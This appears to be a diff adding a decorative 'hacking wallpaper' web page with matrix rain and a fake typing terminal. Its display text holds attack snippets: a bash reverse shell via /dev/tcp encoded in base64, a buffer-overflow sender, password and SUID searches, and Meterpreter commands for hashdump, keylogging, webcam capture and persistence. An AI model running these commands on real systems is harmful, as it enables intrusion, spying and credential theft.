@@ -1,0 +1,628 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no, viewport-fit=cover">
+    <title>HACKING WALLPAPER - by Ndiritu Metasploit</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        body {
+            overflow: hidden;
+            background: #000;
+            font-family: 'Courier New', monospace;
+            color: #0f0;
+            height: 100vh;
+            width: 100vw;
+            touch-action: none;
+        }
+        
+        /* Matrix rain - optimized for mobile */
+        #matrix {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            z-index: 1;
+            opacity: 0.08;
+        }
+        
+        /* Glitch overlay */
+        .glitch-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0, 255, 0, 0.02);
+            z-index: 5;
+            pointer-events: none;
+            animation: glitch-anim 8s infinite;
+        }
+        
+        @keyframes glitch-anim {
+            0%, 90%, 100% { opacity: 0; }
+            92% { opacity: 0.1; transform: translateX(-2px); }
+            94% { opacity: 0; }
+            96% { opacity: 0.05; transform: translateX(2px); }
+            98% { opacity: 0; }
+        }
+        
+        /* Scanlines - subtle for mobile */
+        .scanlines {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: repeating-linear-gradient(
+                to bottom,
+                transparent 0%,
+                rgba(0, 255, 0, 0.02) 1px,
+                transparent 2px
+            );
+            z-index: 6;
+            pointer-events: none;
+        }
+        
+        /* Hacker title - mobile optimized */
+        .hacker-title {
+            position: fixed;
+            top: 8px;
+            left: 10px;
+            color: #0f0;
+            font-size: 14px;
+            font-weight: bold;
+            z-index: 7;
+            text-shadow: 0 0 8px #0f0;
+            animation: glitch 3s infinite;
+        }
+        
+        @keyframes glitch {
+            0%, 80%, 100% { text-shadow: 0 0 8px #0f0; }
+            85% { text-shadow: -2px 0 8px #f0f, 2px 0 8px #0ff; }
+            90% { text-shadow: 0 0 8px #0f0; }
+            95% { text-shadow: 0 -2px 8px #ff0, 0 2px 8px #f00; }
+        }
+        
+        /* Grid layout - mobile responsive */
+        .hack-interface {
+            position: fixed;
+            top: 35px;
+            left: 0;
+            width: 100%;
+            height: calc(100% - 60px);
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            grid-template-rows: 1fr 1fr;
+            gap: 4px;
+            padding: 4px;
+            box-sizing: border-box;
+            z-index: 2;
+        }
+        
+        .hack-panel {
+            background: rgba(0, 15, 0, 0.8);
+            border: 1px solid rgba(0, 255, 0, 0.3);
+            padding: 6px;
+            overflow: hidden;
+            position: relative;
+            border-radius: 3px;
+        }
+        
+        .panel-title {
+            color: #0f0;
+            margin-bottom: 4px;
+            font-weight: bold;
+            border-bottom: 1px solid rgba(0, 255, 0, 0.3);
+            padding-bottom: 3px;
+            font-size: 10px;
+            text-shadow: 0 0 5px rgba(0, 255, 0, 0.3);
+        }
+        
+        .panel-content {
+            height: calc(100% - 20px);
+            overflow: hidden;
+            font-size: 8px;
+            line-height: 1.3;
+            word-wrap: break-word;
+        }
+        
+        /* Terminal - mobile optimized */
+        .active-terminal {
+            position: fixed;
+            bottom: 5px;
+            left: 5px;
+            right: 5px;
+            height: 55px;
+            background: rgba(0, 10, 0, 0.92);
+            border: 1px solid #0f0;
+            box-shadow: 0 0 10px rgba(0, 255, 0, 0.3);
+            z-index: 4;
+            overflow: hidden;
+            display: flex;
+            flex-direction: column;
+            border-radius: 3px;
+        }
+        
+        .terminal-header {
+            padding: 2px 8px;
+            background: rgba(0, 30, 0, 0.9);
+            border-bottom: 1px solid rgba(0, 255, 0, 0.3);
+            color: #0f0;
+            font-weight: bold;
+            font-size: 8px;
+            display: flex;
+            justify-content: space-between;
+        }
+        
+        .terminal-body {
+            flex: 1;
+            padding: 3px 6px;
+            overflow-y: auto;
+            font-size: 7px;
+            line-height: 1.2;
+        }
+        
+        .terminal-input {
+            display: flex;
+            padding: 2px 6px;
+            border-top: 1px solid rgba(0, 255, 0, 0.3);
+            background: rgba(0, 20, 0, 0.9);
+            font-size: 7px;
+        }
+        
+        .prompt {
+            color: #0f0;
+            margin-right: 5px;
+        }
+        
+        /* Cursor */
+        .cursor {
+            display: inline-block;
+            width: 4px;
+            height: 10px;
+            background: #0f0;
+            animation: blink 1s infinite;
+            vertical-align: middle;
+        }
+        
+        .typing-cursor {
+            display: inline-block;
+            width: 4px;
+            height: 10px;
+            background: #0f0;
+            animation: blink 0.7s infinite;
+            vertical-align: middle;
+        }
+        
+        @keyframes blink {
+            0%, 100% { opacity: 1; }
+            50% { opacity: 0; }
+        }
+        
+        /* Signature - mobile */
+        .signature {
+            position: fixed;
+            bottom: 62px;
+            right: 8px;
+            color: rgba(0, 255, 0, 0.4);
+            font-size: 6px;
+            z-index: 7;
+            opacity: 0.5;
+        }
+        
+        /* Progress bar - mobile */
+        .progress-container {
+            width: 100%;
+            background: rgba(0, 20, 0, 0.5);
+            border: 1px solid rgba(0, 255, 0, 0.3);
+            margin: 2px 0;
+            border-radius: 2px;
+        }
+        
+        .progress-bar {
+            height: 6px;
+            background: #0f0;
+            width: 0%;
+            transition: width 0.3s;
+            box-shadow: 0 0 5px #0f0;
+            border-radius: 2px;
+        }
+        
+        /* Syntax highlighting - smaller */
+        .keyword { color: #0ff; }
+        .string { color: #ff0; }
+        .comment { color: #0a0; font-style: italic; }
+        .number { color: #f80; }
+        .function { color: #f0f; }
+        .operator { color: #0f0; }
+        
+        /* Scrollbars - hide on mobile */
+        .panel-content::-webkit-scrollbar,
+        .terminal-body::-webkit-scrollbar {
+            width: 3px;
+        }
+        
+        .panel-content::-webkit-scrollbar-thumb,
+        .terminal-body::-webkit-scrollbar-thumb {
+            background: rgba(0, 255, 0, 0.2);
+            border-radius: 2px;
+        }
+        
+        /* Touch feedback - subtle */
+        .touch-indicator {
+            position: fixed;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            color: rgba(0, 255, 0, 0.1);
+            font-size: 40px;
+            z-index: 8;
+            pointer-events: none;
+            animation: touchRipple 1s ease-out forwards;
+        }
+        
+        @keyframes touchRipple {
+            0% { opacity: 1; transform: translate(-50%, -50%) scale(0.5); }
+            100% { opacity: 0; transform: translate(-50%, -50%) scale(3); }
+        }
+        
+        /* Status dot */
+        .status-dot {
+            display: inline-block;
+            width: 6px;
+            height: 6px;
+            background: #0f0;
+            border-radius: 50%;
+            margin-right: 4px;
+            animation: pulse 2s infinite;
+        }
+        
+        @keyframes pulse {
+            0%, 100% { opacity: 1; box-shadow: 0 0 5px #0f0; }
+            50% { opacity: 0.3; box-shadow: 0 0 2px #0f0; }
+        }
+    </style>
+</head>
+<body>
+    <!-- Effects -->
+    <canvas id="matrix"></canvas>
+    <div class="glitch-overlay"></div>
+    <div class="scanlines"></div>
+    
+    <!-- UI -->
+    <div class="hacker-title">METASPLOIT_254</div>
+    <div class="hack-interface" id="hackInterface"></div>
+    <div class="active-terminal" id="terminal">
+        <div class="terminal-header">
+            <span>root@msf254:~</span>
+            <span><span class="status-dot"></span>LIVE</span>
+        </div>
+        <div class="terminal-body" id="terminalOutput"></div>
+        <div class="terminal-input">
+            <span class="prompt">$</span>
+            <span id="command"></span>
+            <span class="typing-cursor"></span>
+        </div>
+    </div>
+    <div class="signature">by Ndiritu</div>
+    
+    <script>
+        // ===== MATRIX RAIN - Mobile Optimized =====
+        const canvas = document.getElementById('matrix');
+        const ctx = canvas.getContext('2d');
+        
+        function resizeCanvas() {
+            canvas.width = window.innerWidth;
+            canvas.height = window.innerHeight;
+        }
+        resizeCanvas();
+        
+        const chars = "01メタスプロイト";
+        const fontSize = Math.min(10, window.innerWidth / 40);
+        let columns = Math.floor(canvas.width / fontSize);
+        let drops = Array(columns).fill(1);
+        
+        function drawMatrix() {
+            ctx.fillStyle = 'rgba(0, 0, 0, 0.03)';
+            ctx.fillRect(0, 0, canvas.width, canvas.height);
+            
+            ctx.fillStyle = '#0f0';
+            ctx.font = `${fontSize}px monospace`;
+            ctx.textAlign = 'center';
+            
+            for (let i = 0; i < drops.length; i++) {
+                const text = chars[Math.floor(Math.random() * chars.length)];
+                ctx.fillText(text, i * fontSize, drops[i] * fontSize);
+                
+                if (drops[i] * fontSize > canvas.height && Math.random() > 0.975) {
+                    drops[i] = 0;
+                }
+                drops[i]++;
+            }
+        }
+
+        // ===== CODE LIBRARY - Mobile Optimized =====
+        const codeLibrary = {
+            exploits: [
+                `# Buffer Overflow
+<span class="keyword">import</span> socket, struct
+
+<span class="keyword">def</span> <span class="function">create_payload</span>():
+    ret = struct.pack(<span class="string">"<L"</span>, <span class="number">0x7C86467B</span>)
+    payload = <span class="string">"A"</span>*<span class="number">1024</span> + ret
+    <span class="keyword">return</span> payload
+
+<span class="keyword">def</span> <span class="function">exploit</span>(ip, port):
+    <span class="keyword">try</span>:
+        s = socket.socket()
+        s.connect((ip, port))
+        s.send(create_payload())
+        <span class="keyword">print</span>(<span class="string">"[+] Payload sent!"</span>)
+    <span class="keyword">except</span> Exception <span class="keyword">as</span> e:
+        <span class="keyword">print</span>(<span class="string">f"[-] Error: {e}"</span>)`,
+                
+                `# Reverse Shell
+<span class="keyword">import</span> os, base64
+
+<span class="keyword">def</span> <span class="function">gen_shell</span>(ip, port):
+    cmd = <span class="string">f"bash -i >& /dev/tcp/{ip}/{port} 0>&1"</span>
+    enc = base64.b64encode(cmd.encode()).decode()
+    <span class="keyword">print</span>(<span class="string">f"echo {enc} | base64 -d | bash"</span>)`
+            ],
+            
+            network: [
+                `# Port Scanner
+<span class="keyword">import</span> socket
+<span class="keyword">from</span> concurrent.futures <span class="keyword">import</span> ThreadPoolExecutor
+
+<span class="keyword">def</span> <span class="function">scan</span>(ip, port):
+    <span class="keyword">try</span>:
+        <span class="keyword">with</span> socket.socket() <span class="keyword">as</span> s:
+            s.settimeout(1)
+            s.connect((ip, port))
+            <span class="keyword">print</span>(<span class="string">f"[+] Port {port} open"</span>)
+    <span class="keyword">except</span>:
+        <span class="keyword">pass</span>
+
+<span class="keyword">def</span> <span class="function">main</span>(ip):
+    <span class="keyword">with</span> ThreadPoolExecutor(max_workers=50) <span class="keyword">as</span> e:
+        <span class="keyword">for</span> port <span class="keyword">in</span> range(1, 1025):
+            e.submit(scan, ip, port)`,
+                
+                `# Packet Sniffer
+<span class="keyword">from</span> scapy.all <span class="keyword">import</span> *
+
+<span class="keyword">def</span> <span class="function">callback</span>(pkt):
+    <span class="keyword">if</span> pkt.haslayer(TCP):
+        <span class="keyword">print</span>(<span class="string">f"TCP: {pkt[IP].src} -> {pkt[IP].dst}"</span>)
+
+sniff(prn=callback, store=0)`
+            ],
+            
+            privilege: [
+                `# Linux PrivEsc
+<span class="keyword"># SUID Binaries</span>
+find / -perm -4000 -type f 2>/dev/null
+
+<span class="keyword"># Cron Jobs</span>
+crontab -l
+ls -la /etc/cron*
+
+<span class="keyword"># Sudo Rights</span>
+sudo -l
+
+<span class="keyword"># Kernel Exploits</span>
+uname -a
+searchsploit $(uname -r)`,
+                
+                `# Windows PrivEsc
+<span class="keyword"># Patches</span>
+wmic qfe list
+
+<span class="keyword"># Services</span>
+net start
+sc query
+
+<span class="keyword"># Permissions</span>
+icacls "C:\\Program Files\\*"`,
+                
+                `# Weak Configs
+<span class="keyword"># Passwords</span>
+grep -r "password" /etc 2>/dev/null
+
+<span class="keyword"># Backups</span>
+find / -name "*.bak" -type f 2>/dev/null`
+            ],
+            
+            metasploit: [
+                `# Meterpreter
+<span class="comment">// System</span>
+sysinfo
+run post/multi/gather/env
+
+<span class="comment">// Files</span>
+download C:\\Users\\*\\Documents\\
+upload /data/file C:\\Temp
+
+<span class="comment">// Stealth</span>
+screenshot
+webcam_snap
+keyscan_start`,
+                
+                `# Post Exploit
+<span class="comment">// Hashes</span>
+hashdump
+
+<span class="comment">// Persistence</span>
+run persistence -X -i 60 -p 4444
+
+<span class="comment">// Escalate</span>
+getsystem
+run local_exploit_suggester`,
+                
+                `# Commands
+<span class="comment">// Network</span>
+ifconfig
+netstat -ano
+
+<span class="comment">// Process</span>
+ps
+migrate -N explorer.exe
+kill 1234`
+            ]
+        };
+
+        // ===== TYPING EFFECT =====
+        function typeWriter(element, text, speed, callback) {
+            let i = 0;
+            element.innerHTML = '';
+            
+            function typing() {
+                if (i < text.length) {
+                    element.innerHTML += text.charAt(i);
+                    i++;
+                    setTimeout(typing, speed);
+                } else if (callback) {
+                    callback();
+                }
+            }
+            
+            setTimeout(typing, 100);
+        }
+
+        // ===== PANEL CONTROLLER =====
+        function createPanel(panelId, category) {
+            const panel = document.getElementById(panelId);
+            const content = panel.querySelector('.panel-content');
+            const snippets = codeLibrary[category];
+            let currentIndex = 0;
+            
+            function typeNextSnippet() {
+                content.innerHTML = '';
+                const snippet = snippets[currentIndex % snippets.length];
+                
+                typeWriter(content, snippet, 15 + Math.random() * 10, () => {
+                    // Add cursor
+                    const cursor = document.createElement('span');
+                    cursor.className = 'cursor';
+                    content.appendChild(cursor);
+                    
+                    setTimeout(() => {
+                        if (content.contains(cursor)) {
+                            content.removeChild(cursor);
+                        }
+                        currentIndex++;
+                        setTimeout(typeNextSnippet, 2000 + Math.random() * 1500);
+                    }, 3000);
+                });
+            }
+            
+            typeNextSnippet();
+        }
+
+        // ===== TERMINAL =====
+        const terminalCommands = [
+            "nmap -sS -T4 192.168.1.1",
+            "msfconsole -q",
+            "use exploit/multi/handler",
+            "set payload windows/meterpreter/reverse_tcp",
+            "set LHOST 192.168.1.100",
+            "set LPORT 4444",
+            "exploit -j",
+            "sessions -i 1",
+            "sysinfo",
+            "hashdump"
+        ];
+        
+        const terminalOutputs = {
+            "nmap -sS -T4 192.168.1.1": [
+                "Starting Nmap 7.92",
+                "Host up (0.045s)",
+                "22/tcp open  ssh  OpenSSH",
+                "80/tcp open  http Apache",
+                "443/tcp open  ssl/https"
+            ],
+            "msfconsole -q": [
+                "Metasploit Console"
+            ],
+            "use exploit/multi/handler": [
+                "Using payload generic/shell_reverse_tcp"
+            ],
+            "set payload windows/meterpreter/reverse_tcp": [
+                "payload => windows/meterpreter/reverse_tcp"
+            ],
+            "set LHOST 192.168.1.100": [
+                "LHOST => 192.168.1.100"
+            ],
+            "set LPORT 4444": [
+                "LPORT => 4444"
+            ],
+            "exploit -j": [
+                "[*] Exploit running as job",
+                "[*] Started handler on 192.168.1.100:4444"
+            ],
+            "sessions -i 1": [
+                "Meterpreter session opened",
+                "meterpreter >"
+            ],
+            "sysinfo": [
+                "Computer: TARGET-PC",
+                "OS: Windows 10 (Build 19042)",
+                "meterpreter >"
+            ],
+            "hashdump": [
+                "Dumping hashes...",
+                "Admin:500:...:::",
+                "Guest:501:...:::"
+            ]
+        };
+
+        function simulateTerminal() {
+            const output = document.getElementById('terminalOutput');
+            const commandElement = document.getElementById('command');
+            let cmdIndex = 0;
+            
+            function executeNext() {
+                if (cmdIndex >= terminalCommands.length) {
+                    cmdIndex = 0;
+                    setTimeout(executeNext, 3000);
+                    return;
+                }
+                
+                const cmd = terminalCommands[cmdIndex];
+                const outputs = terminalOutputs[cmd] || ["Executed"];
+                
+                typeWriter(commandElement, cmd, 30, () => {
+                    output.innerHTML += `<div><span class="prompt">$</span> ${cmd}</div>`;
+                    commandElement.innerHTML = '';
+                    
+                    let lineIndex = 0;
+                    function typeOutput() {
+                        if (lineIndex < outputs.length) {
+                            const line = document.createElement('div');
+                            output.appendChild(line);
+                            typeWriter(line, outputs[lineIndex], 8, () => {
+                                lineIndex++;
+                                setTimeout(typeOutput, 150);
+                            });
+                        } else {
+                            output.scrollTop = output.scrollHeight;
+                            cmdIndex++;
+                            setTimeout(executeNext, 1500);
+                        }
+                    }
+                    typeOutput();
+                });
+            }
+            
+            executeNext();
+        }
+
+        /
